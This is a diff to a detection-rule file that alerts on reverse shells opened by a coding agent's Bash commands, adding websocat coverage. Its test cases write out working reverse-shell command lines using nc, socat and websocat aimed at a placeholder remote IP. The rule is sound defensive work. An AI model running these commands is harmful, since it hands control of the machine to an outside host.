@@ -52,7 +52,8 @@ rules:
     title: Reverse shell
     description: >-
       An interactive shell is connected to a remote socket (bash -i with
-      /dev/tcp, nc -e, socat exec:). Nobody needs this for coding work.
+      /dev/tcp, nc -e, socat exec:, websocat sh-c:). Nobody needs this for
+      coding work.
     kind: activity
     class: alert
     severity: critical
@@ -87,6 +88,12 @@ rules:
         - any_command:
             name: socat
             args|any_re: "(?i)(^|,|:)(exec|system):"
+        # websocat binds a command to a WebSocket with an exec address.
+        - all:
+            - shell.exfil: websocket_send
+            - any_command:
+                name: websocat
+                args|any_re: "(?i)^(sh-c|exec|cmd):"
     allow:
       host.tags: offsec
     evidence: [target.command, shell.hosts]
@@ -98,6 +105,12 @@ rules:
       - name: nc -e
         event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "nc -e /bin/sh 203.0.113.5 4444" } }
         expect: match
+      - name: shell on a WebSocket
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "websocat wss://203.0.113.5/x sh-c:'bash -i'" } }
+        expect: match
+      - name: local WebSocket bridged to a local command
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "websocat ws://127.0.0.1:8080/x sh-c:'cat'" } }
+        expect: no_match
       - name: socat exec
         event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "socat tcp-connect:203.0.113.5:4444 exec:/bin/sh" } }
         expect: match
